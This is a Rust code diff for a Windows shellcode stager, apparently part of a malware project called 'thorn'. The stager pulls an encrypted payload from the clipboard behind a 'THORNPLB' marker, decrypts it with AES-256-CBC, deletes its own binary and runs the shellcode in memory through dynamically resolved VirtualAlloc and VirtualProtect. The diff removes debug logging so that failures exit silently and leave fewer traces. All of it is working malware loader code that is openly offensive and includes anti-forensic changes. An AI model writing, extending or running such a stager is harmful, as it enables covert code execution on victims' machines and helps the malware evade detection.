@@ -87,76 +87,55 @@ unsafe fn read_clipboard_text() -> Option<String> {
     out
 }
 
-fn debug_log(msg: &str) {
-    use std::io::Write;
-    if std::env::var("THORN_DEBUG").is_err() { return; }
-    if let Ok(tmp) = std::env::var("TEMP") {
-        let path = std::path::PathBuf::from(tmp).join("thorn_clip.log");
-        if let Ok(mut f) = std::fs::OpenOptions::new().create(true).append(true).open(&path) {
-            let _ = writeln!(f, "{}", msg);
-        }
-    }
-}
-
 fn main() {
-    debug_log("stager start");
-
     // 1. Read clipboard text.
     let clip = unsafe { match read_clipboard_text() {
-        Some(t) => { debug_log(&format!("clipboard read OK: {} bytes", t.len())); t },
-        None    => { debug_log("clipboard read FAILED — exiting"); return; },
+        Some(t) => t,
+        None    => return,   // no clipboard text or API resolution failed — exit silently
     }};
 
     // 2. Locate the THORNPLB magic. No magic → not a payload → exit.
     let b64 = match clip.find(CLIP_MAGIC) {
-        Some(i) => { debug_log(&format!("magic found at {}", i)); clip[i + CLIP_MAGIC.len()..].trim() },
-        None    => { debug_log("magic NOT found — exiting"); return; },
+        Some(i) => clip[i + CLIP_MAGIC.len()..].trim(),
+        None    => return,
     };
-    debug_log(&format!("b64 payload: {} chars", b64.len()));
 
     // 3. base64-decode → encrypted bytes.
     let encrypted = match B64.decode(b64) {
-        Ok(v)  => { debug_log(&format!("b64 decoded: {} bytes", v.len())); v },
-        Err(e) => { debug_log(&format!("b64 decode FAILED: {:?} — exiting", e)); return; },
+        Ok(v)  => v,
+        Err(_) => return,
     };
-    if encrypted.is_empty() { debug_log("encrypted empty — exiting"); return; }
+    if encrypted.is_empty() { return; }
 
     // 4. AES-256-CBC decrypt → shellcode.
     let (key, iv) = unsafe { (config::STAGER_CONFIG.key(), config::STAGER_CONFIG.iv()) };
-    debug_log(&format!("key[0..8]={:02x?} iv[0..8]={:02x?}", &key[..8], &iv[..8]));
     let mut dec_buf = encrypted;
     let shellcode = match Aes256CbcDec::new(key.into(), iv.into())
         .decrypt_padded_mut::<Pkcs7>(&mut dec_buf)
     {
-        Ok(sc) => { debug_log(&format!("aes decrypted: {} bytes", sc.len())); decode_blob(sc) },
-        Err(e) => { debug_log(&format!("aes decrypt FAILED: {:?} — exiting", e)); return; },
+        Ok(sc) => decode_blob(sc),
+        Err(_) => return,
     };
-    debug_log(&format!("after decode_blob: {} bytes, [0..2]={:02x?}", shellcode.len(), &shellcode[..2]));
 
     // 5. Self-delete the stager binary, then execute the shellcode inline.
     self_delete();
-    debug_log("calling exec_inline");
     unsafe { exec_inline(&shellcode) };
-    debug_log("exec_inline returned");
 }
 
 unsafe fn exec_inline(sc: &[u8]) {
-    let fn_va = match dynload::virtual_alloc()   { Some(f) => f, None => { debug_log("virtual_alloc resolve FAILED"); return; } };
-    let fn_vp = match dynload::virtual_protect() { Some(f) => f, None => { debug_log("virtual_protect resolve FAILED"); return; } };
+    let fn_va = match dynload::virtual_alloc()   { Some(f) => f, None => return };
+    let fn_vp = match dynload::virtual_protect() { Some(f) => f, None => return };
 
     let mem = fn_va(std::ptr::null_mut(), sc.len(), MEM_COMMIT_RESERVE, PAGE_READWRITE);
-    if mem.is_null() { debug_log("VirtualAlloc returned NULL"); return; }
-    debug_log(&format!("VirtualAlloc OK at {:p}, size {}", mem, sc.len()));
+    if mem.is_null() { return; }
 
     std::ptr::copy_nonoverlapping(sc.as_ptr(), mem as *mut u8, sc.len());
 
     let mut old: u32 = 0;
-    let vp_ok = fn_vp(mem, sc.len(), PAGE_EXECUTE_READ, &mut old);
-    debug_log(&format!("VirtualProtect RX -> {}", vp_ok));
+    fn_vp(mem, sc.len(), PAGE_EXECUTE_READ, &mut old);
 
     // Call the shellcode as a Windows thread start routine in this thread.
     let shellcode_fn: unsafe extern "system" fn(*mut c_void) -> u32 =
         std::mem::transmute(mem);
-    debug_log("jumping into shellcode");
     shellcode_fn(std::ptr::null_mut());
 }
